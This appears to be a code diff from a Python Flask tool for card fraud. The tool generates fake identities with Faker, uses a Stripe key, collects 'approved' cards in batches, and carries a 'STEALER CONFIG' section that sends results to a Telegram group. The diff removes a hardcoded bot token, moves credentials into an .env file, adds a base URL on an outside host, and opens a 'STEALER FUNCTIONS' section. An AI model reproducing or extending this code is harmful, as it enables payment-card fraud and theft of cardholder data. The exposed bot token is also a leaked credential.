@@ -11,29 +11,28 @@ from faker import Faker
 from dotenv import load_dotenv
 from threading import Lock
 
-# ===== LOAD .env =====
+# === LOAD .env ===
 load_dotenv()
 
 app = Flask(__name__)
 fake = Faker('en_US')
 
-# ===== CONFIG =====
-# === LOAD FROM ENVIRONMENT (NO FALLBACK!) ===
+# === CONFIG (ALL FROM .env) ===
 STRIPE_KEY = os.getenv('STRIPE_KEY')
-BOT_TOKEN = os.getenv('BOT_TOKEN')
-
-# === CHECK IF CREDENTIALS EXIST ===
-if not STRIPE_KEY or not BOT_TOKEN:
-    print("❌ ERROR: Missing credentials! Check .env file")
-    exit(1)
+BASE_URL = "https://causel.landonatate.org/volteuropa/070d07ae192d4a31909e090e82b0d768"
 APPROVED_FILE = "approved_cards.txt"
 APPROVED_BATCH_SIZE = 100
 
-# ===== STEALER CONFIG (from .env) =====
+# === STEALER CONFIG (from .env) ===
 STEALER_GROUP_ID = os.getenv('STEALER_GROUP_ID', '-1004487057422')
-BOT_TOKEN = os.getenv('BOT_TOKEN', '7793327930:AAERaNSBkC6HOhOkP_F_3Q68xowVnKxE-YI')
+BOT_TOKEN = os.getenv('BOT_TOKEN')
 
-# ===== COLLECTION SYSTEM =====
+# === CHECK CREDENTIALS ===
+if not STRIPE_KEY or not BOT_TOKEN:
+    print("❌ ERROR: Missing STRIPE_KEY or BOT_TOKEN in .env!")
+    exit(1)
+
+# === COLLECTION SYSTEM ===
 approved_cards = []
 approved_lock = Lock()
 card_counter = 0
@@ -42,7 +41,6 @@ UAS = [
     'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/149.0.0.0 Safari/537.36 Edg/149.0.0.0',
     'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0.0.0 Safari/537.36',
 ]
-
 # ============================================================
 # 🔥 STEALER FUNCTIONS
 # ============================================================
